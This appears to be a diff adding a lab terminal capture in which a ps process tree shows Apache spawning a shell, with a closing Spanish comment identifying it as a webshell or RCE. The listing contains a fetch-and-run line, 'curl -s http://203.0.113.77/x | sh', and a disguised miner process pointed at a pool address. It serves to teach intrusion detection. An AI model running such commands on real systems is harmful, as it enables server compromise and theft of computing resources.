@@ -1,0 +1,19 @@
+analista@lab-ubuntu: ~
+bash
+$ ps -eo pid,ppid,user,cmd --forest | grep -v '\[' | head -16
+    PID    PPID USER     CMD
+      1       0 root     /sbin/init
+    412       1 root     /usr/lib/systemd/systemd-journald
+    655       1 systemd+ /usr/lib/systemd/systemd-resolved
+    801       1 root     /usr/sbin/cron -f
+    844       1 root     sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups
+   2051     844 root      \_ sshd: analista [priv]
+   2120    2051 analista      \_ sshd: analista@pts/0
+   2121    2120 analista          \_ -bash
+   2302    2121 analista              \_ ps -eo pid,ppid,user,cmd --forest
+    910       1 root     /usr/sbin/apache2 -k start
+    913     910 www-data  \_ /usr/sbin/apache2 -k start
+   3377     913 www-data      \_ [[rojo:/bin/sh -c curl -s http://203.0.113.77/x | sh]]
+   3380    3377 www-data          \_ [[rojo:sh]]
+   3391    3380 www-data              \_ [[rojo:./kworkerd --pool 203.0.113.80:3333]]
+$ # ¿Un servidor web que lanza una shell y un "minero"? → webshell / RCE
